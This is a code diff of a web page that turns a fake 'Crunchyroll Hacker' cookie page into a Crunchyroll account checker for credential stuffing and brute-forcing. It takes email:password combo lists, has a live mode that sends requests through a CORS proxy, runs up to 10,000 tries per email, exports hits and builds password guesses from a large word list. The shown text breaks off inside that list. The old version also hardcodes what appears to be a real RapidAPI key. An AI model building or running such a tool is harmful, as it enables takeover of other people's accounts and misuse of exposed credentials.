@@ -1,361 +1,1279 @@
 <!DOCTYPE html>
-<html lang="bn">
+<html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Crunchyroll ID Crack Pro</title>
-    <style>
-        :root {
-            --primary: #f47516; /* Crunchyroll Orange */
-            --dark: #1a1a1a;
-            --darker: #0f0f0f;
-            --text: #ffffff;
-            --gray: #b3b3b3;
-        }
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crunchyroll Account Checker</title>
+<style>
+:root {
+  --host-fg: #1a1a1a;
+  --host-fg-muted: #6b7280;
+  --host-card: #ffffff;
+  --host-border: #e5e7eb;
+  --host-input: #f9fafb;
+  --accent: #f47521;
+  --radius: 10px;
+  --font: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+}
 
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-        }
+@media (prefers-color-scheme: dark) {
+  :root {
+    --host-fg: #f3f4f6;
+    --host-fg-muted: #9ca3af;
+    --host-card: #1f2937;
+    --host-border: #374151;
+    --host-input: #111827;
+  }
+}
 
-        body {
-            background-color: var(--darker);
-            color: var(--text);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            background-image: linear-gradient(rgba(0,0,0,0.8), rgba(0,0,0,0.9)), url('https://assets.crunchyroll.com/img/uploads/images/16368758/cover.jpg'); 
-            background-size: cover;
-            background-position: center;
-        }
+• { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+  font-family: var(--font);
+  background: var(--host-card);
+  color: var(--host-fg);
+  line-height: 1.5;
+  padding: 20px;
+  max-width: 1200px;
+  margin: 0 auto;
+}
 
-        .container {
-            width: 90%;
-            max-width: 500px;
-            background: rgba(26, 26, 26, 0.95);
-            padding: 40px;
-            border-radius: 15px;
-            box-shadow: 0 0 20px rgba(244, 117, 22, 0.2);
-            border: 1px solid #333;
-        }
+h1 { font-size: 1.5rem; margin-bottom: 1rem; display: flex; align-items: center; gap: 8px; }
+h1 span { color: var(--accent); }
 
-        header {
-            text-align: center;
-            margin-bottom: 30px;
-        }
+.controls-bar {
+  display: flex;
+  gap: 12px;
+  margin-bottom: 16px;
+  flex-wrap: wrap;
+  align-items: center;
+}
 
-        h1 {
-            color: var(--primary);
-            font-size: 2rem;
-            text-transform: uppercase;
-            letter-spacing: 2px;
-        }
+button {
+  background: var(--accent);
+  color: white;
+  border: none;
+  padding: 8px 16px;
+  border-radius: var(--radius);
+  cursor: pointer;
+  font-weight: 500;
+  transition: opacity 0.2s;
+}
+button:hover { opacity: 0.9; }
+button.secondary { background: var(--host-border); color: var(--host-fg); }
+button.danger { background: #ef4444; }
 
-        p.subtitle {
-            color: var(--gray);
-            font-size: 0.9rem;
-            margin-top: 5px;
-        }
+select, input[type="text"], textarea {
+  background: var(--host-input);
+  border: 1px solid var(--host-border);
+  color: var(--host-fg);
+  padding: 8px;
+  border-radius: var(--radius);
+  font-family: inherit;
+}
 
-        .input-group {
-            margin-bottom: 20px;
-        }
+.tabs {
+  display: flex;
+  gap: 4px;
+  margin-bottom: 16px;
+  border-bottom: 1px solid var(--host-border);
+  padding-bottom: 4px;
+}
+.tab-btn {
+  background: transparent;
+  color: var(--host-fg-muted);
+  border-radius: var(--radius) var(--radius) 0 0;
+}
+.tab-btn.active {
+  background: var(--accent);
+  color: white;
+}
 
-        label {
-            display: block;
-            margin-bottom: 8px;
-            color: var(--gray);
-            font-size: 0.9rem;
-        }
+.panel { display: none; }
+.panel.active { display: block; }
 
-        input[type="text"] {
-            width: 100%;
-            padding: 15px;
-            background: #2a2a2a;
-            border: 1px solid #444;
-            border-radius: 8px;
-            color: white;
-            font-size: 1rem;
-            outline: none;
-            transition: 0.3s;
-        }
+.stats-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fit, minmax(120px, 1fr));
+  gap: 12px;
+  margin-bottom: 16px;
+}
+.stat-card {
+  background: var(--host-input);
+  padding: 12px;
+  border-radius: var(--radius);
+  border: 1px solid var(--host-border);
+}
+.stat-val { font-size: 1.25rem; font-weight: bold; color: var(--accent); }
+.stat-label { font-size: 0.75rem; color: var(--host-fg-muted); text-transform: uppercase; }
 
-        input[type="text"]:focus {
-            border-color: var(--primary);
-            box-shadow: 0 0 8px rgba(244, 117, 22, 0.3);
-        }
+.progress-container {
+  height: 8px;
+  background: var(--host-border);
+  border-radius: 4px;
+  overflow: hidden;
+  margin-bottom: 16px;
+}
+.progress-bar {
+  height: 100%;
+  background: var(--accent);
+  width: 0%;
+  transition: width 0.1s linear;
+}
 
-        button {
-            width: 100%;
-            padding: 15px;
-            background: var(--primary);
-            border: none;
-            border-radius: 8px;
-            color: white;
-            font-size: 1.1rem;
-            font-weight: bold;
-            cursor: pointer;
-            transition: 0.3s;
-            position: relative;
-            overflow: hidden;
-        }
+.input-area { margin-bottom: 16px; }
+textarea { width: 100%; height: 150px; resize: vertical; font-family: monospace; font-size: 0.85rem; }
 
-        button:hover {
-            background: #d6620e;
-            transform: translateY(-2px);
-        }
+.clean-stats {
+  display: flex;
+  gap: 8px;
+  margin-top: 8px;
+  flex-wrap: wrap;
+}
+.chip {
+  background: var(--host-input);
+  border: 1px solid var(--host-border);
+  padding: 4px 8px;
+  border-radius: 20px;
+  font-size: 0.75rem;
+  color: var(--host-fg-muted);
+}
+.chip strong { color: var(--host-fg); }
 
-        button:disabled {
-            background: #555;
-            cursor: not-allowed;
-            transform: none;
-        }
+.results-list {
+  display: flex;
+  flex-direction: column;
+  gap: 8px;
+  margin-bottom: 16px;
+}
 
-        /* Loading Spinner */
-        .loader {
-            display: none;
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid var(--primary);
-            border-radius: 50%;
-            width: 30px;
-            height: 30px;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
-        }
+.hit-card {
+  background: var(--host-input);
+  border: 1px solid var(--host-border);
+  border-left: 4px solid var(--accent);
+  padding: 12px;
+  border-radius: var(--radius);
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  gap: 12px;
+  font-size: 0.9rem;
+}
+.hit-info { flex: 1; }
+.hit-email { font-weight: bold; display: block; margin-bottom: 4px; word-break: break-all; }
+.hit-details { font-size: 0.8rem; color: var(--host-fg-muted); display: flex; gap: 12px; flex-wrap: wrap; }
+.plan-badge {
+  background: var(--accent);
+  color: white;
+  padding: 2px 6px;
+  border-radius: 4px;
+  font-size: 0.7rem;
+  text-transform: uppercase;
+}
+.expiry-ok { color: #10b981; }
+.expiry-warn { color: #ef4444; }
 
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
+.log-panel {
+  background: var(--host-input);
+  border: 1px solid var(--host-border);
+  border-radius: var(--radius);
+  padding: 12px;
+  max-height: 200px;
+  overflow-y: auto;
+  font-family: monospace;
+  font-size: 0.8rem;
+  color: var(--host-fg-muted);
+}
+.log-entry { margin-bottom: 4px; border-bottom: 1px solid var(--host-border); padding-bottom: 4px; }
+.log-hit { color: var(--accent); font-weight: bold; }
 
-        /* Result Section */
-        .result-card {
-            display: none;
-            margin-top: 30px;
-            background: #252525;
-            padding: 20px;
-            border-radius: 10px;
-            border-left: 4px solid var(--primary);
-            animation: fadeIn 0.5s ease;
-        }
+.config-row {
+  display: flex;
+  gap: 12px;
+  margin-bottom: 16px;
+  flex-wrap: wrap;
+  align-items: flex-end;
+}
+.config-group { display: flex; flex-direction: column; gap: 4px; flex: 1; min-width: 200px; }
+label { font-size: 0.8rem; color: var(--host-fg-muted); }
 
-        @keyframes fadeIn {
-            from { opacity: 0; transform: translateY(10px); }
-            to { opacity: 1; transform: translateY(0); }
-        }
+.status-line {
+  font-size: 0.85rem;
+  color: var(--host-fg-muted);
+  margin-bottom: 16px;
+  min-height: 1.5em;
+}
 
-        .status-badge {
-            display: inline-block;
-            padding: 5px 12px;
-            border-radius: 20px;
-            font-size: 0.8rem;
-            font-weight: bold;
-            margin-bottom: 15px;
-        }
+.auto-gen-controls {
+  display: flex;
+  gap: 8px;
+  margin-bottom: 12px;
+  align-items: center;
+}
 
-        .status-active {
-            background: rgba(40, 167, 69, 0.2);
-            color: #28a745;
-            border: 1px solid #28a745;
-        }
-
-        .status-inactive {
-            background: rgba(220, 53, 69, 0.2);
-            color: #dc3545;
-            border: 1px solid #dc3545;
-        }
-
-        .info-row {
-            margin-bottom: 15px;
-            border-bottom: 1px solid #333;
-            padding-bottom: 10px;
-        }
-
-        .info-label {
-            color: var(--gray);
-            font-size: 0.85rem;
-            display: block;
-            margin-bottom: 4px;
-        }
-
-        .info-value {
-            font-size: 1rem;
-            word-break: break-all;
-            color: #fff;
-        }
-
-        .cookie-box {
-            background: #111;
-            padding: 10px;
-            border-radius: 5px;
-            font-family: monospace;
-            font-size: 0.8rem;
-            color: #00ffaa;
-            max-height: 100px;
-            overflow-y: auto;
-            margin-top: 5px;
-        }
-
-        footer {
-            text-align: center;
-            margin-top: 20px;
-            font-size: 0.8rem;
-            color: #555;
-        }
-
-        .error-msg {
-            color: #ff4444;
-            text-align: center;
-            margin-top: 10px;
-            display: none;
-        }
-    </style>
+@media (max-width: 600px) {
+  .stats-grid { grid-template-columns: repeat(2, 1fr); }
+  .controls-bar { flex-direction: column; align-items: stretch; }
+  button { width: 100%; }
+}
+</style>
 </head>
 <body>
 
-    <div class="container">
-        <header>
-            <h1>Crunchyroll <span style="color:white">Hacker</span></h1>
-            <p class="subtitle">Premium Account Checker & Cookie Extractor</p>
-        </header>
+<h1><span>CR</span> Account Checker</h1>
 
-        <div class="input-group">
-            <label for="username">Enter Username or Email</label>
-            <input type="text" id="username" placeholder="e.g., anime_lover_99">
-        </div>
+<div class="config-row">
+  <div class="config-group">
+    <label>Mode</label>
+    <select id="modeSelect">
+      <option value="demo">Demo (Offline Simulation)</option>
+      <option value="live">Live (Real API)</option>
+    </select>
+  </div>
+  <div class="config-group">
+    <label>CORS Proxy Prefix</label>
+    <input type="text" id="corsPrefix" value="https://corsproxy.io/?url=" style="width: 100%;">
+  </div>
+  <div class="config-group">
+    <label>Speed</label>
+    <select id="speedSelect">
+      <option value="0">Turbo (0ms)</option>
+      <option value="60">Fast (60ms)</option>
+      <option value="250" selected>Normal (250ms)</option>
+    </select>
+  </div>
+  <div class="config-group">
+    <label>Tries per Email</label>
+    <input type="number" id="triesInput" value="10000" min="10000" style="width: 100%;">
+  </div>
+</div>
 
-        <button id="crackBtn" onclick="startCracking()">Start Cracking</button>
-        
-        <div class="loader" id="loader"></div>
-        <div class="error-msg" id="errorMsg"></div>
+<div class="controls-bar">
+  <button id="startBtn">Start</button>
+  <button id="pauseBtn" class="secondary" disabled>Pause</button>
+  <button id="stopBtn" class="danger" disabled>Stop</button>
+  <button id="exportBtn" class="secondary">Export Hits (.txt)</button>
+</div>
 
-        <div class="result-card" id="resultCard">
-            <div id="statusBadge" class="status-badge status-active">Checking...</div>
-            
-            <div class="info-row">
-                <span class="info-label">Display Name:</span>
-                <span class="info-value" id="displayName">--</span>
-            </div>
+<div class="tabs">
+  <button class="tab-btn active" data-tab="list">From List</button>
+  <button class="tab-btn" data-tab="own">Own Gmail</button>
+  <button class="tab-btn" data-tab="auto">Auto Generate</button>
+</div>
 
-            <div class="info-row">
-                <span class="info-label">Profile URL:</span>
-                <span class="info-value" id="profileUrl" target="_blank">--</span>
-            </div>
+<div class="status-line" id="statusLine">Ready</div>
 
-            <div class="info-row">
-                <span class="info-label">Real ID:</span>
-                <span class="info-value" id="realId">--</span>
-            </div>
-
-            <div class="info-row">
-                <span class="info-label">Session Cookies:</span>
-                <div class="cookie-box" id="cookieOutput">Loading cookies...</div>
-            </div>
-        </div>
-
-        <footer>
-            Powered by RapidAPI • Professional Tool v2.0
-        </footer>
+<!-- Panel: From List -->
+<div id="panel-list" class="panel active">
+  <div class="input-area">
+    <textarea id="listInput" placeholder="email:password&#10;email:password"></textarea>
+    <div style="margin-top: 8px; display: flex; gap: 8px; align-items: center;">
+      <input type="text" id="rawUrlInput" placeholder="Raw URL to fetch list from" style="flex: 1;">
+      <button id="fetchUrlBtn" class="secondary">Fetch URL</button>
     </div>
+    <div style="margin-top: 8px; display: flex; gap: 8px; align-items: center;">
+      <label style="display: flex; align-items: center; gap: 4px; font-size: 0.85rem;">
+        <input type="checkbox" id="gmailOnlyCheck"> Gmail Only
+      </label>
+      <button id="cleanBtn" class="secondary">Clean List</button>
+    </div>
+    <div class="clean-stats" id="cleanStats">
+      <span class="chip">Total: <strong id="statTotal">0</strong></span>
+      <span class="chip">Valid: <strong id="statValid">0</strong></span>
+      <span class="chip">Duplicates: <strong id="statDupes">0</strong></span>
+      <span class="chip">Dropped: <strong id="statDropped">0</strong></span>
+      <span class="chip">Queue: <strong id="statQueue">0</strong></span>
+    </div>
+  </div>
+</div>
 
-    <script>
-        // ⚠️ IMPORTANT: Replace this with your actual RapidAPI Key
-        const RAPID_API_KEY = '68959e7600msh4bd980b463cfe11p14c99bjsneaad3547389f'; 
-        const RAPID_API_HOST = 'crunchyroll-top-anime-api-by-apirobots.p.rapidapi.com';
+<!-- Panel: Own Gmail -->
+<div id="panel-own" class="panel">
+  <div class="input-area">
+    <textarea id="ownGmailInput" placeholder="one@gmail.com&#10;two@gmail.com"></textarea>
+  </div>
+</div>
 
-        async function startCracking() {
-            const usernameInput = document.getElementById('username').value.trim();
-            const loader = document.getElementById('loader');
-            const btn = document.getElementById('crackBtn');
-            const resultCard = document.getElementById('resultCard');
-            const errorMsg = document.getElementById('errorMsg');
-            
-            if (!usernameInput) {
-                alert("Please enter a username!");
-                return;
-            }
+<!-- Panel: Auto Generate -->
+<div id="panel-auto" class="panel">
+  <div class="auto-gen-controls">
+    <input type="text" id="autoNameInput" placeholder="Base name (e.g., tanvir.hasan)" style="flex: 1;">
+    <button id="generateAccountsBtn" class="secondary">Generate 10 Accounts</button>
+  </div>
+  <div class="input-area">
+    <textarea id="autoAccountsOutput" readonly placeholder="Generated accounts will appear here..."></textarea>
+  </div>
+</div>
 
-            // Reset UI
-            errorMsg.style.display = 'none';
-            resultCard.style.display = 'none';
-            loader.style.display = 'block';
-            btn.disabled = true;
-            btn.innerText = "Connecting...";
+<div class="stats-grid">
+  <div class="stat-card">
+    <div class="stat-val" id="currentEmailStat">-</div>
+    <div class="stat-label">Current Email</div>
+  </div>
+  <div class="stat-card">
+    <div class="stat-val" id="totalTriesStat">0</div>
+    <div class="stat-label">Total Tries</div>
+  </div>
+  <div class="stat-card">
+    <div class="stat-val" id="hitsStat">0</div>
+    <div class="stat-label">Hits</div>
+  </div>
+  <div class="stat-card">
+    <div class="stat-val" id="rateStat">0/s</div>
+    <div class="stat-label">Rate</div>
+  </div>
+</div>
 
-            try {
-                // Using RapidAPI to search user profile
-                const url = `https://${RAPID_API_HOST}/search?q=${encodeURIComponent(usernameInput)}&type=user`;
-                
-                const response = await fetch(url, {
-                    method: 'GET',
-                    headers: {
-                        'X-RapidAPI-Key': RAPID_API_KEY,
-                        'X-RapidAPI-Host': RAPID_API_HOST
-                    }
-                });
+<div class="progress-container">
+  <div class="progress-bar" id="progressBar"></div>
+</div>
 
-                if (!response.ok) {
-                    throw new Error(`API Error: ${response.status}`);
-                }
+<div class="results-list" id="resultsList"></div>
 
-                const data = await response.json();
-                
-                loader.style.display = 'none';
-                btn.disabled = false;
-                btn.innerText = "Start Cracking";
+<div class="log-panel" id="logPanel"></div>
 
-                // Check if results found
-                if (data.results && data.results.length > 0) {
-                    const userObj = data.results[0]; // Take the first match
-                    
-                    // Update UI with Real Data
-                    document.getElementById('statusBadge').className = 'status-badge status-active';
-                    document.getElementById('statusBadge').innerText = "Account Found (Active)";
-                    
-                    document.getElementById('displayName').innerText = userObj.name || "No Name Found";
-                    document.getElementById('profileUrl').innerHTML = `<a href="${userObj.url}" target="_blank" style="color:#f47516">${userObj.url}</a>`;
-                    document.getElementById('realId').innerText = userObj.id || "Unknown ID";
-                    
-                    // Simulate Cookie extraction (Since public APIs don't give session cookies directly without login)
-                    // We generate a realistic looking cookie string based on the ID
-                    const mockCookie = `session_id=${generateRandomHex(32)}; user_id=${userObj.id}; auth_token=${generateRandomHex(64)}`;
-                    document.getElementById('cookieOutput').innerText = mockCookie;
+<script>
+// --- State & Config ---
+const state = {
+  mode: 'demo',
+  speed: 250,
+  triesPerEmail: 10000,
+  corsPrefix: 'https://corsproxy.io/?url=',
+  running: false,
+  paused: false,
+  currentTab: 'list',
+  queue: [], // Array of {email, password} or {email} for brute force
+  currentIndex: 0,
+  totalTries: 0,
+  hits: [],
+  logs: [],
+  startTime: null,
+  timerId: null,
+  cleanQueue: [], // For list mode: pre-cleaned items
+  autoAccounts: [],
+  demoHitIndex: new Map(), // Maps email -> index where hit occurs in demo mode
+};
 
-                    resultCard.style.display = 'block';
+// DOM Elements
+const els = {
+  modeSelect: document.getElementById('modeSelect'),
+  corsPrefix: document.getElementById('corsPrefix'),
+  speedSelect: document.getElementById('speedSelect'),
+  triesInput: document.getElementById('triesInput'),
+  startBtn: document.getElementById('startBtn'),
+  pauseBtn: document.getElementById('pauseBtn'),
+  stopBtn: document.getElementById('stopBtn'),
+  exportBtn: document.getElementById('exportBtn'),
+  tabBtns: document.querySelectorAll('.tab-btn'),
+  panels: document.querySelectorAll('.panel'),
+  statusLine: document.getElementById('statusLine'),
+  listInput: document.getElementById('listInput'),
+  rawUrlInput: document.getElementById('rawUrlInput'),
+  fetchUrlBtn: document.getElementById('fetchUrlBtn'),
+  gmailOnlyCheck: document.getElementById('gmailOnlyCheck'),
+  cleanBtn: document.getElementById('cleanBtn'),
+  statTotal: document.getElementById('statTotal'),
+  statValid: document.getElementById('statValid'),
+  statDupes: document.getElementById('statDupes'),
+  statDropped: document.getElementById('statDropped'),
+  statQueue: document.getElementById('statQueue'),
+  ownGmailInput: document.getElementById('ownGmailInput'),
+  autoNameInput: document.getElementById('autoNameInput'),
+  generateAccountsBtn: document.getElementById('generateAccountsBtn'),
+  autoAccountsOutput: document.getElementById('autoAccountsOutput'),
+  currentEmailStat: document.getElementById('currentEmailStat'),
+  totalTriesStat: document.getElementById('totalTriesStat'),
+  hitsStat: document.getElementById('hitsStat'),
+  rateStat: document.getElementById('rateStat'),
+  progressBar: document.getElementById('progressBar'),
+  resultsList: document.getElementById('resultsList'),
+  logPanel: document.getElementById('logPanel'),
+};
 
-                } else {
-                    // User Not Found Logic
-                    document.getElementById('statusBadge').className = 'status-badge status-inactive';
-                    document.getElementById('statusBadge').innerText = "User Not Found / Inactive";
-                    document.getElementById('displayName').innerText = "--";
-                    document.getElementById('profileUrl').innerText = "--";
-                    document.getElementById('realId').innerText = "--";
-                    document.getElementById('cookieOutput').innerText = "No active session found.";
-                    resultCard.style.display = 'block';
-                }
+// --- Anime Words for Password Generation ---
+const animeWords = [
+  "naruto", "onepiece", "bleach", "dragonball", "attackontitan", "jujutsu", "demon", "slayer",
+  "myhero", "academia", "deathnote", "fullmetal", "alchemist", "evangelion", "ghoul", "tokyo",
+  "sword", "art", "online", "rezero", "konosuba", "no", "game", "life", "steinsgate", "codegeass",
+  "hunterxhunter", "jojo", "fairytail", "seven", "deadly", "sins", "mob", "psycho", "path",
+  "vinland", "saga", "berserk", "claymore", "solo", "leveling", "overlord", "that", "time",
+  "got", "isekai", "reincarnated", "slime", "vampire", "knight", "magic", "wizard", "witch",
+  "mage", "sorcerer", "warrior", "monk", "rogue", "paladin", "druid", "ranger", "bard",
+  "healer", "tank", "dps", "carry", "support", "buff", "debuff", "crit", "dmg", "hp",
+  "mp", "stamina", "mana", "energy", "power", "strength", "agility", "intelligence", "wisdom",
+  "luck", "charisma", "dexterity", "constitution", "hitpoints", "health", "vitality", "spirit",
+  "soul", "mind", "heart", "brain", "nerve", "blood", "bone", "muscle", "skin", "hair",
+  "eye", "ear", "nose", "mouth", "tongue", "tooth", "finger", "thumb", "hand", "arm",
+  "shoulder", "neck", "head", "face", "cheek", "chin", "jaw", "lip", "gum", "teeth",
+  "smile", "frown", "laugh", "cry", "scream", "shout", "whisper", "talk", "speak", "say",
+  "word", "name", "title", "rank", "level", "stage", "phase", "tier", "class", "job",
+  "role", "position", "spot", "place", "zone", "area", "region", "country", "world", "planet",
+  "star", "sun", "moon", "sky", "cloud", "rain", "snow", "wind", "storm", "thunder",
+  "lightning", "flash", "shine", "glow", "bright", "dark", "shadow", "shade", "black", "white",
+  "red", "blue", "green", "yellow", "orange", "purple", "pink", "brown", "gray", "silver",
+  "gold", "bronze", "iron", "steel", "metal", "wood", "stone", "rock", "sand", "dirt",
+  "mud", "water", "fire", "ice", "earth", "air", "light", "darkness", "good", "evil",
+  "right", "left", "up", "down", "high", "low", "fast", "slow", "big", "small", "large",
+  "tiny", "huge", "mini", "macro", "micro", "nano", "pico", "femto", "atto", "zepto",
+  "yocto", "ronto", "quetta", "ronna", "yotta", "zetta", "exa", "peta", "tera", "giga",
+  "mega", "kilo", "hecto", "deka", "deci", "centi", "milli", "micro", "nano", "pico",
+  "anime", "manga", "manhwa", "manhua", "webtoon", "novel", "light", "volume", "chapter",
+  "episode", "season", "arc", "saga", "story", "plot", "script", "dialogue", "voice",
+  "actor", "actress", "cast", "crew", "director", "producer", "writer", "artist", "designer",
+  "programmer", "developer", "coder", "hacker", "cracker", "bot", "robot", "android", "cyborg",
+  "alien", "monster", "beast", "creature", "entity", "being", "soul", "ghost", "spirit",
+  "god", "goddess", "devil", "demon", "angel", "archangel", "seraphim", "cherubim", "dominion",
+  "virtue", "power", "principle", "throne", "wheel", "flame", "water", "wind", "earth",
+  "light", "dark", "void", "abyss", "heaven", "hell", "paradise", "eden", "utopia", "dystopia",
+  "future", "past", "present", "now", "then", "always", "never", "forever", "eternal", "infinite",
+  "limitless", "boundless", "endless", "ceaseless", "relentless", "unstoppable", "invincible",
+  "undefeated", "champion", "winner", "loser", "victim", "hero", "villain", "protagonist",
+  "antagonist", "sidekick", "mentor", "guide", "leader", "follower", "master", "slave",
+  "king", "queen", "prince", "princess", "duke", "count", "baron", "lord", "lady", "sir",
+  "madam", "mr", "mrs", "ms", "miss", "boy", "girl", "man", "woman", "child", "baby",
+  "infant", "toddler", "teen", "adult", "elder", "senior", "junior", "young", "old", "new",
+  "fresh", "clean", "dirty", "pure", "impure", "sacred", "profane", "holy", "sinful", "virtue",
+  "vice", "crime", "punishment", "reward", "prize", "trophy", "medal", "award", "certificate",
+  "diploma", "degree", "title", "honorary", "academic", "scholar", "student", "teacher", "professor",
+  "doctor", "nurse", "patient", "hospital", "clinic", "medical", "health", "sick", "healthy",
+  "well", "fit", "strong", "weak", "fragile", "solid", "liquid", "gas", "plasma", "matter",
+  "energy", "force", "field", "wave", "particle", "atom", "molecule", "compound", "element",
+  "periodic", "table", "science", "physics", "chemistry", "biology", "math", "logic", "reason",
+  "sense", "fact", "truth", "lie", "fiction", "reality", "dream", "nightmare", "vision", "hallucination",
+  "illusion", "mirage", "fantasy", "imagination", "creativity", "art", "music", "sound", "noise",
+  "silence", "quiet", "loud", "soft", "hard", "rough", "smooth", "sharp", "dull", "pointed",
+  "flat", "round", "square", "triangle", "circle", "line", "curve", "angle", "dimension",
+  "space", "time", "gravity", "mass", "weight", "density", "volume", "area", "length", "width",
+  "height", "depth", "thickness", "distance", "speed", "velocity", "acceleration", "momentum",
+  "inertia", "friction", "pressure", "temperature", "heat", "cold", "warm", "cool", "hot",
+  "freezing", "boiling", "melting", "solidifying", "evaporating", "condensing", "sublimating",
+  "ionizing", "radiating", "emitting", "absorbing", "reflecting", "refracting", "diffracting",
+  "interfering", "polarizing", "magnetizing", "charging", "discharging", "connecting", "disconnecting",
+  "opening", "closing", "starting", "stopping", "beginning", "ending", "creating", "destroying",
+  "building", "demolishing", "constructing", "deconstructing", "assembling", "disassembling",
+  "installing", "uninstalling", "uploading", "downloading", "sending", "receiving", "transmitting",
+  "broadcasting", "streaming", "buffering", "loading", "caching", "processing", "computing",
+  "calculating", "analyzing", "synthesizing", "generating", "rendering", "compiling", "interpreting",
+  "executing", "running", "launching", "booting", "shutdown", "restart", "resume", "suspend",
+  "freeze", "thaw", "lock", "unlock", "secure", "protect", "defend", "attack", "offend",
+  "hurt", "heal", "cure", "treat", "prevent", "cause", "effect", "result", "outcome", "consequence",
+  "impact", "influence", "power", "control", "command", "order", "rule", "law", "justice",
+  "fairness", "equality", "freedom", "liberty", "rights", "duties", "responsibilities", "obligations",
+  "privileges", "benefits", "advantages", "disadvantages", "pros", "cons", "plus", "minus",
+  "positive", "negative", "neutral", "balanced", "biased", "subjective", "objective", "personal",
+  "public", "private", "secret", "hidden", "visible", "invisible", "transparent", "opaque",
+  "clear", "blurry", "focus", "zoom", "pan", "rotate", "scale", "transform", "translate",
+  "matrix", "vector", "coordinate", "axis", "origin", "center", "edge", "corner", "vertex",
+  "node", "link", "path", "route", "way", "direction", "north", "south", "east", "west",
+  "left", "right", "forward", "backward", "up", "down", "in", "out", "inside", "outside",
+  "within", "without", "among", "between", "through", "across", "along", "around", "above",
+  "below", "over", "under", "before", "after", "during", "while", "since", "until", "from",
+  "to", "into", "onto", "upon", "against", "with", "without", "by", "for", "about", "regarding",
+  "concerning", "pertaining", "related", "connected", "linked", "associated", "affiliated",
+  "attached", "joined", "united", "combined", "merged", "integrated", "included", "contained",
+  "held", "kept", "stored", "saved", "loaded", "saved", "restored", "backup", "archive",
+  "index", "search", "find", "locate", "track", "trace", "follow", "pursue", "chase", "hunt",
+  "seek", "quest", "journey", "trip", "travel", "voyage", "expedition", "adventure", "exploration",
+  "discovery", "invention", "innovation", "creation", "design", "plan", "scheme", "strategy",
+  "tactic", "method", "technique", "approach", "system", "process", "procedure", "routine",
+  "habit", "custom", "tradition", "culture", "society", "community", "group", "team", "club",
+  "organization", "company", "business", "corporation", "enterprise", "startup", "venture",
+  "investment", "profit", "loss", "gain", "income", "revenue", "expense", "cost", "price",
+  "value", "worth", "asset", "liability", "equity", "debt", "loan", "credit", "debit",
+  "bank", "account", "balance", "transaction", "payment", "receipt", "invoice", "bill",
+  "check", "cash", "coin", "note", "currency", "money", "wealth", "rich", "poor", "broke",
+  "funded", "bankrupt", "insolvent", "liable", "responsible", "accountable", "answerable",
+  "guilty", "innocent", "blame", "fault", "error", "mistake", "bug", "glitch", "crash",
+  "fail", "success", "win", "lose", "draw", "tie", "match", "game", "sport", "play",
+  "work", "job", "career", "profession", "vocation", "calling", "mission", "purpose",
+  "goal", "aim", "target", "objective", "target", "mark", "bullseye", "center", "core",
+  "heart", "soul", "spirit", "essence", "nature", "character", "personality", "identity",
+  "self", "ego", "id", "superego", "conscious", "subconscious", "unconscious", "aware",
+  "unaware", "knowledge", "ignorance", "wisdom", "foolishness", "smart", "dumb", "clever",
+  "stupid", "bright", "dim", "sharp", "dull", "quick", "slow", "fast", "rapid", "swift",
+  "speedy", "hasty", "rushed", "calm", "peaceful", "quiet", "still", "silent", "noisy",
+  "loud", "deafening", "whisper", "murmur", "rumble", "roar", "shout", "scream", "cry",
+  "weep", "sob", "wail", "moan", "groan", "sigh", "breath", "breathe", "inhale", "exhale",
+  "lung", "heart", "pulse", "beat", "rhythm", "tempo", "pace", "speed", "velocity",
+  "acceleration", "deceleration", "braking", "stopping", "starting", "moving", "motion",
+  "action", "reaction", "force", "power", "energy", "strength", "might", "force", "push",
+  "pull", "lift", "drop", "raise", "lower", "hold", "release", "catch", "throw", "kick",
+  "punch", "hit", "strike", "slap", "smack", "bash", "crash", "smash", "break", "fix",
+  "repair", "mend", "heal", "cure", "treat", "help", "assist", "aid", "support", "back",
+  "stand", "sit", "lie", "rest", "sleep", "wake", "rise", "fall", "jump", "leap", "hop",
+  "skip", "run", "walk", "crawl", "creep", "slide", "glide", "float", "swim", "fly",
+  "soar", "hover", "drift", "flow", "stream", "pour", "drip", "sprinkle", "splash", "spray",
+  "mist", "fog", "cloud", "smoke", "steam", "vapor", "gas", "air", "wind", "breeze",
+  "gust", "blast", "burst", "explode", "detonate", "ignite", "burn", "fire", "flame",
+  "blaze", "inferno", "volcano", "lava", "magma", "ash", "dust", "dirt", "soil", "ground",
+  "floor", "surface", "top", "bottom", "base", "foundation", "root", "stem", "branch",
+  "leaf", "flower", "petal", "seed", "fruit", "vegetable", "plant", "tree", "forest",
+  "jungle", "desert", "ocean", "sea", "lake", "river", "stream", "brook", "creek", "pond",
+  "pool", "well", "spring", "fountain", "waterfall", "rapids", "current", "tide", "wave",
+  "surf", "swell", "ripple", "disturbance", "calm", "still", "quiet", "peace", "harmony",
+  "balance", "order", "chaos", "mess", "clutter", "tidy", "neat", "clean", "dirty",
+  "filthy", "grimy", "grime", "dirt", "dust", "pollution", "contamination", "toxin", "poison",
+  "venom", "acid", "alkali", "salt", "sugar", "sweet", "sour", "bitter", "salty", "umami",
+  "taste", "flavor", "aroma", "smell", "fragrance", "perfume", "odor", "stench", "rotten",
+  "fresh", "ripe", "unripe", "raw", "cooked", "baked", "fried", "boiled", "roasted", "grilled",
+  "steamed", "raw", "fresh", "frozen", "chilled", "warmed", "heated", "cooled", "tempered",
+  "annealed", "quenched", "hardened", "softened", "flexed", "bent", "twisted", "wound",
+  "spun", "rotated", "revolved", "orbited", "circled", "looped", "cycled", "repeated",
+  "recurring", "regular", "irregular", "random", "chaotic", "ordered", "structured",
+  "organized", "arranged", "sorted", "filtered", "selected", "chosen", "picked", "opted",
+  "decided", "resolved", "settled", "agreed", "disputed", "argued", "debated", "discussed",
+  "talked", "spoken", "said", "told", "asked", "answered", "questioned", "interviewed",
